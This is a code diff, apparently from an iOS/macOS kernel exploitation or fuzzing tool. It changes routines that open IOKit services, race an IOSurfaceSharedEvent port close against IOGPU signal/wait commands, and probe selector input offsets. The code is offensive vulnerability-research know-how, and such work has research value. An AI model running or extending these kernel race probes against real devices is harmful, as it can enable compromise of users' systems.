@@ -2365,11 +2365,13 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                         // 5) IOSurfaceSharedEvent (sel=36) port close race vs IOGPU cmd_id=3 (signal) / cmd_id=4 (wait)
                         int ev36Ok = 0, ev36Nz = 0;
                         uint32_t ev36FirstNz = 0;
-                        if (subHitSz > 0 && srEvSvc) {
+                        if (subHitSz > 0 && srS_ac) {
+                            dispatch_queue_t ev36Q = dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0);
+                            dispatch_group_t ev36Grp = dispatch_group_create();
                             uint8_t *cq36In = (uint8_t *)calloc(1, cqHitSz ? cqHitSz : 0x408);
                             for (int e36i = 0; e36i < 12; e36i++) {
                                 kp_io_connect_t ev36Conn = 0;
-                                if (io->serviceOpen(srEvSvc, mach_task_self(), 0, &ev36Conn) != KERN_SUCCESS || !ev36Conn) continue;
+                                if (io->serviceOpen(srS_ac, mach_task_self(), 0, &ev36Conn) != KERN_SUCCESS || !ev36Conn) continue;
                                 uint64_t s36i = 0ULL, s36o[2] = {0, 0};
                                 uint32_t s36oc = 2;
                                 kern_return_t s36r = io->callMethod(ev36Conn, 36, &s36i, 1, NULL, 0, s36o, &s36oc, NULL, NULL);
@@ -2407,7 +2409,7 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                 memcpy(cbIn + 16, &sz3, 4);
                                 __block atomic_int ev36Gate = 0;
                                 __block kern_return_t ev36SubKr = KERN_FAILURE;
-                                dispatch_group_async(sGrp, sQ, ^{
+                                dispatch_group_async(ev36Grp, ev36Q, ^{
                                     uint64_t sc36[4] = { (uint64_t)qId36, 0, 1, (uint64_t)subHitSz };
                                     uint32_t oc36 = 1; uint64_t out36 = 0;
                                     atomic_store_explicit(&ev36Gate, 1, memory_order_release);
@@ -2420,7 +2422,7 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                 if (e36Delay > 0) usleep((useconds_t)e36Delay);
                                 io->serviceClose(ev36Conn);
                                 mach_port_deallocate(mach_task_self(), (mach_port_name_t)pt36);
-                                dispatch_group_wait(sGrp, DISPATCH_TIME_FOREVER);
+                                dispatch_group_wait(ev36Grp, DISPATCH_TIME_FOREVER);
                                 usleep(5000);
                                 if (ev36SubKr == KERN_SUCCESS) ev36Ok++;
                                 if (nqKr == KERN_SUCCESS && nqOut[0]) {
@@ -4100,6 +4102,7 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                 }
 
                 // sel=1 (stIn=432, qword[0]=userPtr for IOMemoryDescriptor) and sel=6 (stIn=4008, u32[0]<=1000, u8[4004]!=0)
+                NSMutableArray<NSString *> *s1OffHits = [NSMutableArray array];
                 uint8_t *s1In432 = (uint8_t *)calloc(1, 432);
                 vm_address_t s1UserBuf = 0;
                 kern_return_t s1Kr = (kern_return_t)0xe00002bd, s1FreshKr = (kern_return_t)0xe00002bd;
@@ -4120,7 +4123,6 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                         io->serviceClose(m2CFresh);
                     }
                     // sel=1 offset probe: place liveSid at 4-byte offsets 0x00..0x180 inside zeroed 432B buffer (besides uptr@0)
-                    NSMutableArray<NSString *> *s1OffHits = [NSMutableArray array];
                     uint8_t *s1Scan = (uint8_t *)calloc(1, 432);
                     if (s1Scan && liveSid) {
                         for (size_t off = 0; off <= 0x180 && s1OffHits.count < 8; off += 4) {
